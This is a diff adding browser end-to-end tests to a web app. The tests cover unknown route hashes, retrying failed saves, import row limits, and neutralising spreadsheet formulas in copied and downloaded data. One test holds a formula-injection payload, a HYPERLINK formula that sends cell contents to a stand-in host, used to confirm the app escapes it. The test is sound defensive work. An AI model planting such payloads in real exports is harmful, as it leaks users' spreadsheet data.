@@ -1759,4 +1759,55 @@ const flow = (name, hash, run, o = {}) =>
     await p.waitForSelector('#main h1:not([aria-busy] h1)')
     A.equal(await p.inputValue('#edit-notes'), 'Half a paragraph')
   })
+  for (const hash of ['%', '100%25%', 'constructor', 'toString-x'])
+    flow(`an address nobody has, #${hash}, opens Home`, hash, async (p) => {
+      A.equal(await p.evaluate(() => App.S.at.name), 'home')
+  })
+  flow('a file that got another name keeps it when the save is tried again', 'home', async (p, { toast, saved }) => {
+    await p.evaluate(() => {
+      const add = PreviewData.add
+      window.up = 0
+      PreviewData.file = async (f) => (window.up++, { name: f.name.replace('.pdf', ' (2).pdf') })
+      PreviewData.add = async () => {
+        PreviewData.add = add
+        throw new Error('The CRM is not answering.')
+      }
+      App.openAdd({ type: 'material', raw: {} })
+    })
+    await p.setInputFiles('#dialog input[data-in=pickfile]', { name: 'Primer.pdf', mimeType: 'application/pdf', buffer: Buffer.from('invented') })
+    await p.fill('#add-title', 'A primer of our own')
+    await p.keyboard.press('Control+Enter')
+    await toast('The CRM is not answering.')
+    await p.keyboard.press('Control+Enter')
+    await p.waitForSelector('.done')
+    A.equal((await saved('material', 'A primer of our own')).values.File, 'Primer (2).pdf')
+    A.equal(await p.evaluate(() => window.up), 1)
+  })
+  flow('more files or rows than fit say how many were read', 'home', async (p) => {
+    await p.evaluate(() => App.openAdd())
+    await p.setInputFiles('#addfiles', Array.from({ length: 53 }, (_, i) => ({ name: `Guide ${i + 1}.pdf`, mimeType: 'application/pdf', buffer: Buffer.from('x') })))
+    await p.waitForSelector('.many .hint:has-text("Only the first 50 were read. Add the other 3 next.")')
+    await p.evaluate(() => App.acts.clearadd())
+    await p.fill('#addbox', ['Question\tTopic', ...Array.from({ length: 204 }, (_, i) => `What is number ${i}?\tValuation`)].join('\n'))
+    await p.waitForSelector('.many .hint:has-text("Only the first 200 were read. Add the other 4 next.")')
+  })
+  flow('rows copied for a sheet start no formula there, as in the download', 'questions', async (p) => {
+    const rows = await p.evaluate(async () => {
+      const mk = (n, q) => ({ id: 'QST-990' + n, type: 'question', values: { Question: q, Topic: 'Valuation' }, from: {} }),
+        out = {}
+      App.take({ ...App.D, records: [mk(1, '=HYPERLINK("https://sheet.example/?"&A1,"Answer")'), mk(2, '-2+3'), mk(3, 'What is a DCF?')] })
+      App.render()
+      Object.defineProperty(navigator, 'clipboard', { value: { writeText: async (t) => (out.copy = t) } })
+      App.acts.copyall()
+      URL.createObjectURL = (b) => ((out.file = b.text()), 'blob:none')
+      HTMLAnchorElement.prototype.click = () => {}
+      PreviewData.preview = false
+      App.acts.download()
+      PreviewData.preview = true
+      return { copy: out.copy.split('\n').slice(1).map((l) => l.split('\t')[0]).sort(), file: await out.file }
+    })
+    A.deepEqual(rows.copy, [`'-2+3`, `'=HYPERLINK("https://sheet.example/?"&A1,"Answer")`, 'What is a DCF?'])
+    A.match(rows.file, /^'-2\+3,/m)
+    A.match(rows.file, /^"'=HYPERLINK/m)
+  })
 })
